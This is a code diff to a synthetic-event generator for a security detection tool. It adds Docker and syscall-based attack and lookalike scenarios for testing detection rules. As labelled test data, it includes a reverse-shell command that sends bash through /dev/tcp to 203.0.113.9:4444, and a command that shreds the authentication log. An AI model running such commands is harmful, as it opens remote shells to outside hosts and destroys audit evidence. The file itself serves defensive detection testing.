@@ -22,7 +22,7 @@ import urllib.parse
 import urllib.request
 from datetime import datetime, time, timedelta, timezone
 
-from . import auditd, runtime_rules
+from . import auditd, docker_events, runtime_rules
 from .db import iso, utcnow
 
 EMPLOYEES = ["alice", "bob", "carol", "dave", "erin", "frank", "grace", "heidi"]
@@ -939,23 +939,24 @@ def _audit_value(text):
     return text.encode().hex().upper() if '"' in text else f'"{text}"'
 
 
-def _syscall(number, exe, uid, auid, euid, pid, key):
+def _syscall(number, exe, uid, auid, euid, pid, key, tty="(none)", ppid=None):
     ses = _UNSET if auid == _UNSET else 7
-    return (f'arch=c000003e syscall={number} success=yes exit=0 ppid={pid - 1} pid={pid} auid={auid} uid={uid} '
-            f'euid={euid} ses={ses} tty=(none) comm="{exe.rsplit("/", 1)[-1][:15]}" exe="{exe}" key="{key}"')
+    return (f'arch=c000003e syscall={number} success=yes exit=0 ppid={ppid or pid - 1} pid={pid} auid={auid} uid={uid} '
+            f'euid={euid} ses={ses} tty={tty} comm="{exe.rsplit("/", 1)[-1][:15]}" exe="{exe}" key="{key}"')
 
 
 def _enriched(uid, auid, euid):
     return f'\x1dUID="{_NAMES[uid]}" AUID="{_NAMES[auid]}" EUID="{_NAMES[euid]}"'
 
 
-def _run(exe, args, uid=0, auid=_UNSET, euid=None):
+def _run(exe, args, uid=0, auid=_UNSET, euid=None, tty="(none)", ppid=None):
     """One program start: its SYSCALL and EXECVE records."""
     euid = uid if euid is None else euid
 
     def records(pid):
         argv = " ".join(f"a{i}={_audit_value(a)}" for i, a in enumerate(args))
-        return [("SYSCALL", _syscall(59, exe, uid, auid, euid, pid, "wp_exec") + " items=0" + _enriched(uid, auid, euid)),
+        return [("SYSCALL", _syscall(59, exe, uid, auid, euid, pid, "wp_exec", tty, ppid) + " items=0"
+                 + _enriched(uid, auid, euid)),
                 ("EXECVE", f"argc={len(args)} {argv}")]
     return records
 
@@ -968,6 +969,65 @@ def _write(exe, path, key, uid=0, auid=1000, created=True):
         return [("SYSCALL", _syscall(257, exe, uid, auid, uid, pid, key) + " a2=241 items=2" + _enriched(uid, auid, uid)),
                 ("PATH", f'item=0 name="{parent}" nametype=PARENT'), ("PATH", f'item=1 name="{path}" nametype={kind}')]
     return records
+
+
+def _call(exe, number, uid=0, auid=_UNSET, paths=(), a0=0, a1=0, a2=0, ip=None, port=None):
+    """One system call of any kind, with the paths or the network address it names."""
+    def records(pid):
+        out = [("SYSCALL", _syscall(number, exe, uid, auid, uid, pid, "wp_syscall")
+                + f" a0={a0:x} a1={a1:x} a2={a2:x} items={len(paths)}" + _enriched(uid, auid, uid))]
+        out += [("PATH", f'item={i} name="{path}" nametype={kind}') for i, (kind, path) in enumerate(paths)]
+        if ip:
+            address = "".join(f"{int(part):02X}" for part in ip.split("."))
+            out.append(("SOCKADDR", f"saddr=0200{port:04X}{address}{'0' * 16}"))
+        return out
+    return records
+
+
+def _sample(action):
+    """A sample action of falco_rules.py as audit records."""
+    kind, *rest = action
+    if kind == "run":
+        argv, options = rest
+        return _run(argv[0], argv, **options)
+    if kind == "write":
+        exe, path, options = rest
+        return _write(exe, path, "wp_extended", **options)
+    if kind == "call":
+        exe, number, options = rest
+        return _call(exe, number, **options)
+    exe, path = rest
+    if kind == "read":
+        return _call(exe, 257, auid=1000, paths=[("NORMAL", path)])
+    parent = ("PARENT", path.rsplit("/", 1)[0] + "/")
+    if kind == "delete":
+        return _call(exe, 263, auid=1000, paths=[parent, ("DELETE", path)])
+    return _call(exe, 83, auid=1000, paths=[parent, ("CREATE", path)])
+
+
+def _docker_scenario(name, actions):
+    """A builder of events from Docker collector records, one action every 20 seconds."""
+    def build(day, rng):
+        start, events = _at(day, 13, 10), []
+        for i, (_, kind, box, process) in enumerate(actions):
+            stamp = start + timedelta(seconds=20 * i)
+            record = {"watchpost_docker": 1, "ts": stamp.timestamp(), "host": "web01", "kind": kind,
+                      "container": {"id": f"{i + 1:064x}", "name": "app", "image": "nginx:latest", "user": "1000", **box}}
+            if process:
+                record["process"] = {"pid": 4100 + 10 * i, **process}
+            event = docker_events.build_event(record, f"demo:{name}", iso(stamp))
+            runtime_rules.add_unit(event, event["raw"])
+            event.update(message=f"[SYNTHETIC] {event['message']}", wire=json.dumps(record))
+            events.append(event)
+        return events
+    return build
+
+
+def wire(name, events):
+    """(format, text) that sends a runtime scenario the way its collector would."""
+    if events and "wire" in events[0]:
+        return "docker", "\n".join(e["wire"] for e in events)
+    return "auditd", "\n".join(e["raw"] for e in events)
 
 
 def _module(name, auid):
@@ -994,7 +1054,7 @@ def _audit_scenario(name, actions):
                      for kind, body in action(4100 + 10 * i)]
             event = auditd.build_event([auditd.parse_line(line) for line in lines], f"demo:{name}", "web01")
             runtime_rules.add_unit(event, event["raw"])
-            event.update(source=f"demo:{name}", src_ip="10.0.0.10", dest_ip="10.0.0.10",
+            event.update(source=f"demo:{name}", src_ip="10.0.0.10", dest_ip=event["dest_ip"] or "10.0.0.10",
                          message=f"[SYNTHETIC] {event['message']}")
             events.append(event)
         return events
@@ -1031,9 +1091,9 @@ _RUNTIME_CASES = {
     "reverse_shell": (
         _BASH, [_run(_BASH, ["bash", "-c", "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"], uid=33)],
         "A shell is sent to another machine through /dev/tcp.",
-        [_run("/usr/bin/nc.openbsd", ["nc", "-zv", "10.0.0.20", "22"], uid=1000, auid=1000),
+        [_run("/usr/bin/ssh", ["ssh", "-N", "-L", "8080:127.0.0.1:80", "ops@10.0.0.20"], uid=1000, auid=1000),
          _run("/usr/bin/grep", ["grep", "/dev/tcp/", "/var/www/app.php"], uid=1000, auid=1000)],
-        "A port check with netcat, and a search for the /dev/tcp text."),
+        "An SSH tunnel, and a search for the /dev/tcp text."),
     "log_tampering": (
         "/usr/bin/shred", [_run("/usr/bin/shred", ["shred", "-u", "/var/log/auth.log"], auid=1000)],
         "The authentication log is shredded.",
@@ -1092,6 +1152,22 @@ for _n, (_short, (_subject, _bad, _bad_text, _good, _good_text)) in enumerate(_R
         "expected": {}, "lookalike_of": _rule, "resembles": _techniques, "description": _good_text}
 
 
+for _definition in runtime_rules.falco_rules.RULES:
+    _rule = _definition["id"]
+    _builder = _docker_scenario if _definition["collection"] == "docker" else (
+        lambda name, actions: _audit_scenario(name, [_sample(a) for a in actions]))
+    _attack, _benign = _definition["samples"]
+    _techniques = [t["id"] for t in _definition["techniques"]]
+    _build = _builder(f"{_rule}_attack", _attack)
+    _last = _build(demo_day(None), None)[-1]   # the alert's subject, as the rule itself names it
+    RUNTIME_SCENARIOS[f"{_rule}_attack"] = {
+        "build": _build, "malicious": True, "runtime": _rule, "techniques": _techniques,
+        "expected": {_rule: f"web01|{_definition['subject'](_last)}".lower()}, "description": _definition["name"] + "."}
+    RUNTIME_SCENARIOS[f"{_rule}_lookalike"] = {
+        "build": _builder(f"{_rule}_lookalike", _benign), "malicious": False, "runtime": _rule, "expected": {},
+        "lookalike_of": _rule, "resembles": _techniques, "description": f"Ordinary activity: {_definition['name']} must stay quiet."}
+
+
 def build(scenario_names=None, seed=7, now=None):
     """Return {scenario: [events]} for the requested scenarios (default: the demo dataset)."""
     rng = random.Random(seed)
@@ -1142,7 +1218,7 @@ def main(argv=None):
         with open(args.out, "w") as handle:
             for name, events in batches.items():
                 for event in events:
-                    handle.write((event["raw"] if name in RUNTIME_SCENARIOS else json.dumps(event)) + "\n")
+                    handle.write((wire(name, [event])[1] if name in RUNTIME_SCENARIOS else json.dumps(event)) + "\n")
         print(f"wrote {sum(map(len, batches.values()))} synthetic events to {args.out}")
         return 0
 
@@ -1160,10 +1236,11 @@ def main(argv=None):
 
     opener = urllib.request.build_opener(NoIngestRedirect)
     for name, events in batches.items():
-        if name in RUNTIME_SCENARIOS:   # auditd records: the JSON format has no process fields
-            query = urllib.parse.urlencode({"format": "auditd", "source": f"demo:{name}", "synthetic": 1})
+        if name in RUNTIME_SCENARIOS:   # collector records: the JSON format has no process fields
+            fmt, text = wire(name, events)
+            query = urllib.parse.urlencode({"format": fmt, "source": f"demo:{name}", "synthetic": 1})
             path, kind = f"/api/ingest/upload?{query}", "text/plain"
-            body = "\n".join(e["raw"] for e in events).encode()
+            body = text.encode()
         else:
             path, kind = "/api/ingest", "application/json"
             body = json.dumps({"source": f"demo:{name}", "synthetic": True, "events": events}).encode()
